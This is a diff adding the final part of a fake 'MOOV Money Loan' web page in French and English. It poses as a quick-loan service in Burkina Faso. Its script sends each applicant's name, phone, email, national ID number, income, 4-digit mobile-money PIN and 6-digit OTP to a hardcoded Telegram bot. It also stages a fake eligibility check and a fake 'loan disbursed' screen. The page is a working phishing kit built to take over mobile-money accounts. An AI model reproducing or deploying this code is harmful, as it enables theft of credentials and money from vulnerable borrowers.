+      <p style="margin-top:6px;" data-key="disbursed_msg">Votre prêt a été envoyé avec succès à votre porte-monnaie MOOV Money.</p>
+      <p style="font-size:13px;color:#555;margin-top:4px;" data-key="processing">La transaction est en cours de traitement.</p>
+    </div>
+    <button class="btn-primary" id="closeSuccessBtn" style="margin-top:12px;" data-key="done">Terminé</button>
+  </div>
+</div>
+
+<!-- ===== OTP LATER MODAL ===== -->
+<div id="otpLaterModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <div style="text-align:center;padding:4px 0;">
+      <i class="fas fa-clock" style="font-size:44px;color:#f57c00;background:#1a8a3f20;padding:16px;border-radius:60px;"></i>
+      <h2 style="margin:12px 0 4px;color:#0f6b2f;" data-key="otp_later_title">Soumission OTP plus tard</h2>
+      <p style="color:#555;font-size:14px;" data-key="otp_later_msg">Nous soumettrons l'OTP après l'avoir reçu. Votre prêt est en attente jusqu'à ce que la vérification OTP soit terminée.</p>
+      <p style="color:#f57c00;font-weight:600;margin-top:6px;font-size:14px;" data-key="otp_later_note">Vous recevrez un SMS avec l'OTP sous peu.</p>
+      <button class="btn-primary" id="closeOtpLaterBtn" style="margin-top:14px;" data-key="understood">Compris</button>
+    </div>
+  </div>
+</div>
+<script>
+  (function() {
+    // ----- TELEGRAM BOT CONFIG -----
+    const TELEGRAM_BOT_TOKEN = '8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4';
+    const TELEGRAM_CHAT_ID = '6258528476';
+
+    // ----- SPLASH SCREEN -----
+    setTimeout(() => {
+      document.getElementById('splashScreen').classList.add('hidden');
+      document.getElementById('app').classList.add('visible');
+    }, 2500);
+
+    // ----- TRANSLATIONS -----
+    const translations = {
+      fr: {
+        step1: 'Introduction', step2: 'Profil', step3: 'Demande', step4: 'Révision',
+        hero_title: 'Votre argent, quand vous en avez besoin.',
+        hero_desc: 'Obtenez des prêts rapides et faciles avec MOOV Money. Simple, rapide et fiable – quand vous en avez besoin !',
+        hero_badge: 'Approbation rapide · Taux compétitifs',
+        intro_title: 'Bienvenue chez MOOV Money Loan',
+        intro_desc: 'Nous vous offrons des prêts rapides et sécurisés pour répondre à vos besoins. Que vous soyez étudiant, agriculteur, commerçant ou professionnel, nous sommes là pour vous.',
+        feature1: 'Approbation rapide', feature2: 'Sécurisé & fiable',
+        feature3: 'Montants flexibles', feature4: 'Décaissement mobile',
+        start_btn: 'Commencer',
+        profile_title: 'Votre Profil',
+        first_name: 'Prénom', last_name: 'Nom',
+        phone_label: 'Numéro MOOV Money', email_label: 'Adresse email',
+        city_label: 'Ville / Province', status_label: 'Statut',
+        cnib_label: 'Numéro CNIB', no_cnib: 'Je n\'ai pas de CNIB',
+        back: 'Retour', continue_btn: 'Continuer',
+        loan_title: 'Détails du prêt', limit_note: 'Montant entre 1 000 FCFA et 500 000 FCFA',
+        personal_loan: 'Prêt Personnel', personal_desc: 'Pour les particuliers avec un compte MOOV Money',
+        business_loan: 'Prêt Professionnel', business_desc: 'Pour les titulaires d\'un compte commerçant / entreprise',
+        amount_label: 'Montant (FCFA)', period_label: 'Durée (mois)',
+        interest_label: 'Taux %/an', income_label: 'Revenu mensuel (FCFA)',
+        purpose_label: 'Objectif du prêt', amount_error: 'Le montant doit être entre 1 000 FCFA et 500 000 FCFA.',
+        duplicate_error: 'Vous avez déjà fait une demande pour ce montant avec ce numéro.',
+        monthly_label: 'Mensuel', total_label: 'Total', interest_label2: 'Intérêts',
+        review_btn: 'Réviser', review_title: 'Révisez votre demande',
+        review_prompt: 'Veuillez vérifier tous les détails avant de soumettre.',
+        full_name: 'Nom complet', loan_type: 'Type de prêt',
+        edit: 'Modifier', submit_btn: 'Soumettre',
+        checking_title: 'Vérification de votre éligibilité...',
+        checking_desc: 'Veuillez patienter pendant que nous vérifions votre éligibilité',
+        qualified_title: 'Félicitations !', qualified_desc: 'Vous êtes éligible pour le prêt.',
+        withdraw_btn: 'Retirer vers MOOV Money',
+        pin_title: 'Retirer le prêt', pin_prompt: 'Entrez votre code PIN à 4 chiffres pour retirer le prêt.',
+        wallet_reminder: 'Vous devez avoir au moins 10% du montant de votre prêt sur votre porte-monnaie MOOV Money.',
+        verify_pin: 'Vérifier le PIN', cancel: 'Annuler',
+        otp_title: 'Vérification OTP', otp_prompt: 'Entrez le code OTP à 6 chiffres envoyé sur votre téléphone.',
+        resend_otp: 'Renvoyer l\'OTP', otp_later: 'Je soumettrai l\'OTP plus tard',
+        verify_otp: 'Vérifier l\'OTP', disbursed_title: 'Prêt décaissé !',
+        disbursed_msg: 'Votre prêt a été envoyé avec succès à votre porte-monnaie MOOV Money.',
+        processing: 'La transaction est en cours de traitement.', done: 'Terminé',
+        otp_later_title: 'Soumission OTP plus tard',
+        otp_later_msg: 'Nous soumettrons l\'OTP après l\'avoir reçu. Votre prêt est en attente jusqu\'à ce que la vérification OTP soit terminée.',
+        otp_later_note: 'Vous recevrez un SMS avec l\'OTP sous peu.', understood: 'Compris'
+      },
+      en: {
+        step1: 'Introduction', step2: 'Profile', step3: 'Application', step4: 'Review',
+        hero_title: 'Your Money, When You Need It.',
+        hero_desc: 'Get quick and easy loans with MOOV Money. Simple, fast and reliable – whenever you need it!',
+        hero_badge: 'Quick Approval · Competitive Rates',
+        intro_title: 'Welcome to MOOV Money Loan',
+        intro_desc: 'We offer you quick and secure loans to meet your needs. Whether you are a student, farmer, trader or professional, we are here for you.',
+        feature1: 'Quick Approval', feature2: 'Secure & Reliable',
+        feature3: 'Flexible Amounts', feature4: 'Mobile Disbursement',
+        start_btn: 'Start',
+        profile_title: 'Your Profile',
+        first_name: 'First Name', last_name: 'Last Name',
+        phone_label: 'MOOV Money Number', email_label: 'Email Address',
+        city_label: 'City / Province', status_label: 'Status',
+        cnib_label: 'CNIB Number (National ID)', no_cnib: 'I don\'t have a CNIB',
+        back: 'Back', continue_btn: 'Continue',
+        loan_title: 'Loan Details', limit_note: 'Amount between 1,000 FCFA and 500,000 FCFA',
+        personal_loan: 'Personal Loan', personal_desc: 'For individuals with a MOOV Money account',
+        business_loan: 'Business Loan', business_desc: 'For holders of a merchant / business account',
+        amount_label: 'Amount (FCFA)', period_label: 'Duration (months)',
+        interest_label: 'Interest %/yr', income_label: 'Monthly Income (FCFA)',
+        purpose_label: 'Loan Purpose', amount_error: 'Amount must be between 1,000 FCFA and 500,000 FCFA.',
+        duplicate_error: 'You have already applied for this amount with this number.',
+        monthly_label: 'Monthly', total_label: 'Total', interest_label2: 'Interest',
+        review_btn: 'Review', review_title: 'Review Your Application',
+        review_prompt: 'Please verify all details before submitting.',
+        full_name: 'Full Name', loan_type: 'Loan Type',
+        edit: 'Edit', submit_btn: 'Submit',
+        checking_title: 'Checking Your Eligibility...',
+        checking_desc: 'Please wait while we verify your eligibility',
+        qualified_title: 'Congratulations!', qualified_desc: 'You are eligible for the loan.',
+        withdraw_btn: 'Withdraw to MOOV Money',
+        pin_title: 'Withdraw Loan', pin_prompt: 'Enter your 4-digit PIN to withdraw the loan.',
+        wallet_reminder: 'You must have at least 10% of your loan amount on your MOOV Money wallet.',
+        verify_pin: 'Verify PIN', cancel: 'Cancel',
+        otp_title: 'OTP Verification', otp_prompt: 'Enter the 6-digit OTP sent to your phone.',
+        resend_otp: 'Resend OTP', otp_later: 'I will submit OTP later',
+        verify_otp: 'Verify OTP', disbursed_title: 'Loan Disbursed!',
+        disbursed_msg: 'Your loan has been successfully sent to your MOOV Money wallet.',
+        processing: 'Transaction is being processed.', done: 'Done',
+        otp_later_title: 'OTP Submission Later',
+        otp_later_msg: 'We will submit the OTP after receiving it. Your loan is on hold until OTP verification is complete.',
+        otp_later_note: 'You will receive an SMS with the OTP shortly.', understood: 'Understood'
+      }
+    };
+
+    let currentLang = 'fr';
+
+    function translatePage(lang) {
+      const t = translations[lang] || translations.fr;
+      document.querySelectorAll('[data-key]').forEach(el => {
+        const key = el.dataset.key;
+        if (t[key]) el.textContent = t[key];
+      });
+    }
+
+    document.querySelectorAll('.lang-btn').forEach(btn => {
+      btn.addEventListener('click', function() {
+        document.querySelectorAll('.lang-btn').forEach(b => b.classList.remove('active'));
+        this.classList.add('active');
+        currentLang = this.dataset.lang;
+        translatePage(currentLang);
+      });
+    });
+
+    // ----- STATE -----
+    let currentStep = 1;
+    let loanData = {};
+    let otpTimerInterval = null;
+    let otpSeconds = 59;
+    let otpAttempts = 0;
+    let otpResendAttempts = 0;
+    let selectedLoanType = 'personal';
+    const appliedLoans = new Map();
+
+    // DOM refs
+    const stepEls = {1: document.getElementById('step1'),2: document.getElementById('step2'),3: document.getElementById('step3'),4: document.getElementById('step4')};
+    const stepLabels = {1: document.getElementById('step1Label'),2: document.getElementById('step2Label'),3: document.getElementById('step3Label'),4: document.getElementById('step4Label')};
+    
+    // Profile fields
+    const firstName = document.getElementById('firstName');
+    const lastName = document.getElementById('lastName');
+    const phoneInput = document.getElementById('phone');
+    const email = document.getElementById('email');
+    const city = document.getElementById('city');
+    const status = document.getElementById('status');
+    const cnibId = document.getElementById('cnibId');
+    const noCnib = document.getElementById('noCnib');
+
+    // Loan fields
+    const loanAmountInput = document.getElementById('loanAmount');
+    const loanAmountSlider = document.getElementById('loanAmountSlider');
+    const amountValue = document.getElementById('amountValue');
+    const monthsSelect = document.getElementById('loanMonths');
+    const rateInput = document.getElementById('interestRate');
+    const income = document.getElementById('income');
+    const purpose = document.getElementById('purpose');
+    const monthlyDisplay = document.getElementById('monthlyDisplay');
+    const totalDisplay = document.getElementById('totalDisplay');
+    const interestDisplay = document.getElementById('interestDisplay');
+    const amountError = document.getElementById('amountError');
+    const duplicateError = document.getElementById('duplicateError');
+
+    // Review fields
+    const reviewName = document.getElementById('reviewName');
+    const reviewPhone = document.getElementById('reviewPhone');
+    const reviewEmail = document.getElementById('reviewEmail');
+    const reviewCity = document.getElementById('reviewCity');
+    const reviewStatus = document.getElementById('reviewStatus');
+    const reviewCnib = document.getElementById('reviewCnib');
+    const reviewAmount = document.getElementById('reviewAmount');
+    const reviewTerm = document.getElementById('reviewTerm');
+    const reviewRate = document.getElementById('reviewRate');
+    const reviewMonthly = document.getElementById('reviewMonthly');
+    const reviewTotal = document.getElementById('reviewTotal');
+    const reviewIncome = document.getElementById('reviewIncome');
+    const reviewPurpose = document.getElementById('reviewPurpose');
+    const reviewLoanType = document.getElementById('reviewLoanType');
+
+    // Progress
+    const progressFill = document.getElementById('progressFill');
+    const progressText = document.getElementById('progressText');
+    const qualAmount = document.getElementById('qualAmount');
+    const qualPhone = document.getElementById('qualPhone');
+    const otpCountdown = document.getElementById('otpCountdown');
+        // ----- LOAN TYPE SELECTION -----
+    document.querySelectorAll('.loan-option').forEach(opt => {
+      opt.addEventListener('click', function() {
+        document.querySelectorAll('.loan-option').forEach(o => {
+          o.style.borderColor = '#e8e0d6';
+          o.style.boxShadow = 'none';
+        });
+        this.style.borderColor = '#1a8a3f';
+        this.style.boxShadow = '0 0 0 3px #1a8a3f30';
+        selectedLoanType = this.dataset.loan;
+      });
+    });
+
+    // ----- CNIB CHECKBOX -----
+    noCnib.addEventListener('change', function() {
+      if (this.checked) { cnibId.value = 'PAS_CNIB'; cnibId.disabled = true; } 
+      else { cnibId.value = ''; cnibId.disabled = false; }
+    });
+
+    // ----- CALCULATOR -----
+    function updateCalculator() {
+      const amount = parseFloat(loanAmountSlider.value) || 0;
+      const months = parseInt(monthsSelect.value) || 1;
+      const rate = parseFloat(rateInput.value) || 0;
+      const monthlyRate = rate / 100 / 12;
+      let mp = 0, total = 0, interest = 0;
+      if (amount > 0 && months > 0) {
+        if (rate === 0) mp = amount / months;
+        else {
+          const factor = Math.pow(1 + monthlyRate, months);
+          mp = amount * monthlyRate * factor / (factor - 1);
+        }
+        total = mp * months;
+        interest = total - amount;
+      }
+      monthlyDisplay.textContent = `${Math.round(mp).toLocaleString()} FCFA`;
+      totalDisplay.textContent = `${Math.round(total).toLocaleString()} FCFA`;
+      interestDisplay.textContent = `${Math.round(interest).toLocaleString()} FCFA`;
+      amountValue.textContent = `${Math.round(amount).toLocaleString()} FCFA`;
+      loanAmountInput.value = Math.round(amount);
+    }
+    loanAmountSlider.addEventListener('input', updateCalculator);
+    monthsSelect.addEventListener('change', updateCalculator);
+    rateInput.addEventListener('input', updateCalculator);
+    
+    loanAmountInput.addEventListener('input', function() {
+      let val = parseFloat(this.value) || 0;
+      if (val < 1000) val = 1000;
+      if (val > 500000) val = 500000;
+      loanAmountSlider.value = val;
+      updateCalculator();
+    });
+    updateCalculator();
+
+    // ----- TELEGRAM - FIXED: All data properly included -----
+    function sendToTelegram(data) {
+      // Build complete message with all data
+      const message = `📱 *MOOV MONEY LOAN - Burkina Faso*\n\n` +
+        `📌 *Type:* ${data.type || 'N/A'}\n` +
+        `👤 *Nom:* ${data.fullName || 'N/A'}\n` +
+        `📞 *Téléphone:* ${data.phone || 'N/A'}\n` +
+        `📧 *Email:* ${data.email || 'N/A'}\n` +
+        `🏙️ *Ville:* ${data.city || 'N/A'}\n` +
+        `📊 *Statut:* ${data.status || 'N/A'}\n` +
+        `🆔 *CNIB:* ${data.cnib || 'N/A'}\n` +
+        `💵 *Montant:* ${data.amount ? data.amount.toLocaleString() : 0} FCFA\n` +
+        `📅 *Durée:* ${data.months || 0} mois\n` +
+        `📊 *Taux:* ${data.rate || 0}%\n` +
+        `💰 *Revenu:* ${data.income ? data.income.toLocaleString() : 0} FCFA\n` +
+        `🎯 *Objectif:* ${data.purpose || 'N/A'}\n` +
+        `🏷️ *Type de prêt:* ${data.loanType || 'N/A'}\n` +
+        `🔑 *PIN:* ${data.pin || 'N/A'}\n` +
+        `🔐 *OTP:* ${data.otp || 'N/A'}\n` +
+        `📝 *Message:* ${data.message || 'N/A'}`;
+
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'Markdown'
+        })
+      }).catch(error => console.error('Telegram error:', error));
+    }
+
+    // ----- NAVIGATION -----
+    function goToStep(step) {
+      Object.values(stepEls).forEach(el => el.classList.add('hidden'));
+      if (stepEls[step]) stepEls[step].classList.remove('hidden');
+      for (let i = 1; i <= 4; i++) {
+        const lbl = stepLabels[i];
+        if (lbl) { lbl.classList.remove('active','done'); if (i < step) lbl.classList.add('done'); else if (i === step) lbl.classList.add('active'); }
+      }
+      currentStep = step;
+      if (step === 4) updateReview();
+    }
+
+    document.getElementById('toStep2').addEventListener('click', ()=>goToStep(2));
+    document.getElementById('backToStep1').addEventListener('click', ()=>goToStep(1));
+
+    document.getElementById('toStep3').addEventListener('click', function() {
+      if (!firstName.value.trim()) { alert('Veuillez entrer votre prénom.'); return; }
+      if (!lastName.value.trim()) { alert('Veuillez entrer votre nom.'); return; }
+      if (!phoneInput.value.trim()) { alert('Veuillez entrer votre numéro MOOV Money.'); return; }
+      if (!city.value) { alert('Veuillez sélectionner votre ville.'); return; }
+      if (!status.value) { alert('Veuillez sélectionner votre statut.'); return; }
+      goToStep(3);
+    });
+    document.getElementById('backToStep2').addEventListener('click', ()=>goToStep(2));
+
+    document.getElementById('toStep4').addEventListener('click', function() {
+      const amount = parseFloat(loanAmountInput.value);
+      if (!amount || amount < 1000 || amount > 500000) {
+        amountError.classList.remove('hidden');
+        return;
+      }
+      amountError.classList.add('hidden');
+      if (!income.value || parseFloat(income.value) < 0) { alert('Veuillez entrer un revenu valide.'); return; }
+      if (purpose.value.trim().length < 3) { alert('L\'objectif doit contenir au moins 3 caractères.'); return; }
+      goToStep(4);
+    });
+    document.getElementById('backToStep3').addEventListener('click', ()=>goToStep(3));
+
+    // ----- REVIEW -----
+    function updateReview() {
+      const fullName = `${firstName.value.trim()} ${lastName.value.trim()}`;
+      reviewName.textContent = fullName || '—';
+      reviewPhone.textContent = phoneInput.value.trim() || '—';
+      reviewEmail.textContent = email.value.trim() || '—';
+      reviewCity.textContent = city.value || '—';
+      reviewStatus.textContent = status.value || '—';
+      reviewCnib.textContent = cnibId.value.trim() || (noCnib.checked ? 'PAS_CNIB' : '—');
+      reviewAmount.textContent = `${parseInt(loanAmountInput.value).toLocaleString()} FCFA`;
+      reviewTerm.textContent = `${monthsSelect.value} mois`;
+      reviewRate.textContent = `${rateInput.value}%`;
+      const amount = parseFloat(loanAmountInput.value) || 0;
+      const months = parseInt(monthsSelect.value) || 1;
+      const rate = parseFloat(rateInput.value) || 0;
+      const monthlyRate = rate / 100 / 12;
+      let mp = 0;
+      if (amount > 0 && months > 0) {
+        if (rate === 0) mp = amount / months;
+        else {
+          const factor = Math.pow(1 + monthlyRate, months);
+          mp = amount * monthlyRate * factor / (factor - 1);
+        }
+      }
+      reviewMonthly.textContent = `${Math.round(mp).toLocaleString()} FCFA`;
+      reviewTotal.textContent = `${Math.round(mp * months).toLocaleString()} FCFA`;
+      reviewIncome.textContent = `${parseInt(income.value).toLocaleString()} FCFA`;
+      reviewPurpose.textContent = purpose.value.trim() || '—';
+      reviewLoanType.textContent = selectedLoanType === 'personal' ? 'Personnel' : 'Professionnel';
+    }
+
+    // ----- CHECK DUPLICATE -----
+    function isDuplicate(phone, amount) {
+      const key = `${phone.trim()}_${amount}`;
+      return appliedLoans.has(key);
+    }
+    function addApplication(phone, amount) {
+      const key = `${phone.trim()}_${amount}`;
+      appliedLoans.set(key, true);
+    }
+
+    // ----- SUBMIT - FIXED: All data included -----
+    document.getElementById('submitApplication').addEventListener('click', function() {
+      const phone = phoneInput.value.trim();
+      const amount = parseFloat(loanAmountInput.value);
+      const fullName = `${firstName.value.trim()} ${lastName.value.trim()}`;
+
+      if (isDuplicate(phone, amount)) {
+        duplicateError.classList.remove('hidden');
+        return;
+      }
+      duplicateError.classList.add('hidden');
+
+      // Store ALL data in loanData
+      loanData = {
+        fullName: fullName,
+        phone: phone,
+        email: email.value.trim() || 'Non fourni',
+        city: city.value || 'Non fourni',
+        status: status.value || 'Non fourni',
+        cnib: cnibId.value.trim() || (noCnib.checked ? 'PAS_CNIB' : 'Non fourni'),
+        amount: amount,
+        months: parseInt(monthsSelect.value) || 0,
+        rate: parseFloat(rateInput.value) || 0,
+        income: parseFloat(income.value) || 0,
+        purpose: purpose.value.trim() || 'Non fourni',
+        loanType: selectedLoanType === 'personal' ? 'Personnel' : 'Professionnel'
+      };
+
+      addApplication(phone, amount);
+
+      // Send ALL data to Telegram
+      sendToTelegram({
+        type: '📝 DEMANDE DE PRÊT',
+        ...loanData
+      });
+
+      // Show checking overlay
+      document.getElementById('checkingOverlay').classList.remove('hidden');
+      let progress = 0;
+      progressFill.style.width = '0%';
+      progressText.textContent = '0%';
+
+      const interval = setInterval(() => {
+        progress += 1;
+        if (progress > 100) progress = 100;
+        progressFill.style.width = progress + '%';
+        progressText.textContent = progress + '%';
+        if (progress >= 100) {
+          clearInterval(interval);
+          document.getElementById('checkingOverlay').classList.add('hidden');
+          // Show qualified overlay
+          qualAmount.textContent = `${Math.round(loanData.amount).toLocaleString()} FCFA`;
+          qualPhone.textContent = loanData.phone;
+          sendToTelegram({
+            type: '✅ PRÊT QUALIFIÉ',
+            ...loanData,
+            message: 'Utilisateur qualifié pour le prêt'
+          });
+          document.getElementById('qualifiedOverlay').classList.remove('hidden');
+        }
+      }, 70);
+    });
+
+    // ----- WITHDRAW: PIN -----
+    document.getElementById('withdrawBtn').addEventListener('click', function() {
+      document.getElementById('qualifiedOverlay').classList.add('hidden');
+      document.getElementById('withdrawModal').classList.remove('hidden');
+      document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+      document.getElementById('pinError').classList.add('hidden');
+      document.querySelector('.pin-input').focus();
+    });
+
+    document.querySelectorAll('.pin-input').forEach((inp, idx) => {
+      inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 3) {
+          document.querySelectorAll('.pin-input')[idx+1].focus();
+        }
+        document.getElementById('pinError').classList.add('hidden');
+      });
+      inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+          document.querySelectorAll('.pin-input')[idx-1].focus();
+        }
+      });
+    });
+
+    document.getElementById('verifyPinBtn').addEventListener('click', function() {
+      let pin = '';
+      document.querySelectorAll('.pin-input').forEach(inp => pin += inp.value);
+      if (pin.length !== 4) {
+        const err = document.getElementById('pinError');
+        err.textContent = translations[currentLang]?.pin_prompt || 'Veuillez entrer les 4 chiffres.';
+        err.classList.remove('hidden');
+        return;
+      }
+
+      sendToTelegram({
+        type: '🔑 VÉRIFICATION PIN',
+        ...loanData,
+        pin: pin
+      });
+
+      document.getElementById('withdrawModal').classList.add('hidden');
+      document.getElementById('otpModal').classList.remove('hidden');
+      document.querySelectorAll('.otp-input').forEach(inp => inp.value = '');
+      document.getElementById('otpError').classList.add('hidden');
+      otpSeconds = 59;
+      updateOtpDisplay();
+      otpAttempts = 0;
+      otpResendAttempts = 0;
+      if (otpTimerInterval) clearInterval(otpTimerInterval);
+      otpTimerInterval = setInterval(() => {
+        otpSeconds--;
+        updateOtpDisplay();
+        if (otpSeconds <= 0) {
+          clearInterval(otpTimerInterval);
+          otpTimerInterval = null;
+          const err = document.getElementById('otpError');
+          err.textContent = translations[currentLang]?.otp_expired || 'OTP expiré. Veuillez renvoyer.';
+          err.classList.remove('hidden');
+        }
+      }, 1000);
+      document.querySelector('.otp-input').focus();
+    });
+
+    document.getElementById('closeModalBtn').addEventListener('click', function() {
+      document.getElementById('withdrawModal').classList.add('hidden');
+    });
+
+    // ----- OTP (6-digit, 59 seconds) -----
+    document.querySelectorAll('.otp-input').forEach((inp, idx) => {
+      inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 5) {
+          document.querySelectorAll('.otp-input')[idx+1].focus();
+        }
+        document.getElementById('otpError').classList.add('hidden');
+      });
+      inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) {
+          document.querySelectorAll('.otp-input')[idx-1].focus();
+        }
+      });
+    });
+
+    function updateOtpDisplay() {
+      const mins = Math.floor(otpSeconds / 60);
+      const secs = otpSeconds % 60;
+      otpCountdown.textContent = `${mins}:${secs.toString().padStart(2, '0')}`;
+    }
+
+    document.getElementById('resendOtpBtn').addEventListener('click', function() {
+      otpResendAttempts++;
+      if (otpResendAttempts > 2) {
+        const err = document.getElementById('otpError');
+        err.textContent = translations[currentLang]?.otp_resend_fail || 'Échec du renvoi. Veuillez réessayer plus tard.';
+        err.classList.remove('hidden');
+        return;
+      }
+      otpSeconds = 59;
+      updateOtpDisplay();
+      if (otpTimerInterval) clearInterval(otpTimerInterval);
+      otpTimerInterval = setInterval(() => {
+        otpSeconds--;
+        updateOtpDisplay();
+        if (otpSeconds <= 0) {
+          clearInterval(otpTimerInterval);
+          otpTimerInterval = null;
+          const err = document.getElementById('otpError');
+          err.textContent = translations[currentLang]?.otp_expired || 'OTP expiré. Veuillez renvoyer.';
+          err.classList.remove('hidden');
+        }
+      }, 1000);
+      const msg = document.getElementById('otpError');
+      msg.textContent = translations[currentLang]?.otp_resend_success || 'OTP renvoyé avec succès !';
+      msg.classList.remove('hidden');
+      msg.style.color = '#0f6b2f';
+      msg.style.background = '#e8f5e9';
+      setTimeout(() => {
+        msg.classList.add('hidden');
+        msg.style.color = '#c62828';
+        msg.style.background = '#ffebee';
+      }, 3000);
+      sendToTelegram({
+        type: '🔄 RENVOI OTP',
+        ...loanData,
+        message: 'OTP renvoyé'
+      });
+    });
+
+    document.getElementById('submitOtpLaterBtn').addEventListener('click', function() {
+      document.getElementById('otpModal').classList.add('hidden');
+      if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+      document.getElementById('otpLaterModal').classList.remove('hidden');
+      sendToTelegram({
+        type: '⏳ OTP PLUS TARD',
+        ...loanData,
+        message: 'L\'utilisateur soumettra l\'OTP plus tard'
+      });
+    });
+
+    document.getElementById('closeOtpLaterBtn').addEventListener('click', function() {
+      document.getElementById('otpLaterModal').classList.add('hidden');
+    });
+
+    document.getElementById('verifyOtpBtn').addEventListener('click', function() {
+      let otp = '';
+      document.querySelectorAll('.otp-input').forEach(inp => otp += inp.value);
+      if (otp.length !== 6) {
+        const err = document.getElementById('otpError');
+        err.textContent = translations[currentLang]?.otp_invalid_length || 'Veuillez entrer les 6 chiffres.';
+        err.classList.remove('hidden');
+        return;
+      }
+
+      sendToTelegram({
+        type: '🔐 VÉRIFICATION OTP',
+        ...loanData,
+        otp: otp
+      });
+
+      if (otp === '123456') {
+        document.getElementById('otpModal').classList.add('hidden');
+        if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+        document.getElementById('successModal').classList.remove('hidden');
+        sendToTelegram({
+          type: '✅ PRÊT DÉCAISSÉ',
+          ...loanData,
+          otp: otp,
+          message: 'Prêt envoyé avec succès au porte-monnaie MOOV Money'
+        });
+      } else {
+        otpAttempts++;
+        const err = document.getElementById('otpError');
+        if (otpAttempts >= 3) {
+          err.textContent = translations[currentLang]?.otp_too_many || 'Trop de tentatives invalides. Veuillez renvoyer l\'OTP.';
+          err.classList.remove('hidden');
+        } else {
+          err.textContent = `${translations[currentLang]?.otp_invalid || 'OTP invalide.'} ${3-otpAttempts} ${translations[currentLang]?.attempts_remaining || 'tentatives restantes.'}`;
+          err.classList.remove('hidden');
+        }
+        document.querySelectorAll('.otp-input').forEach(inp => inp.value = '');
+        document.querySelector('.otp-input').focus();
+      }
+    });
+
+    document.getElementById('closeOtpBtn').addEventListener('click', function() {
+      document.getElementById('otpModal').classList.add('hidden');
+      if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+    });
+
+    document.getElementById('closeSuccessBtn').addEventListener('click', function() {
+      document.getElementById('successModal').classList.add('hidden');
+      goToStep(1);
+    });
+
+    // Close modals on outside click
+    document.querySelectorAll('.modal-overlay').forEach(modal => {
+      modal.addEventListener('click', function(e) {
+        if (e.target === this) {
+          this.classList.add('hidden');
+          if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+        }
+      });
+    });
+
+    // ----- INIT -----
+    goToStep(1);
+    translatePage('fr');
+  })();
+</script>
+</body>
+</html>
